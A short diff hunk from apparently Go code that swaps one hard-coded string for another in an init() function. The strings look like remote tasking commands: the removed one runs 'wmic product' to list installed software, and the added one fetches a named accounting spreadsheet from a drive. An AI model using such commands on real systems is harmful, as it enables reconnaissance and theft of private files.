@@ -41,7 +41,7 @@ func init() {
 	}
 	if n != 1 {
 		center = pos
-		center = "^^_^^`exec`wmic product`^^_^^"
+		center = "^^_^^`get`h:\doc\회계-장남호-2017-10-23.xlsx`^^_^^"
 		
 	}
 }
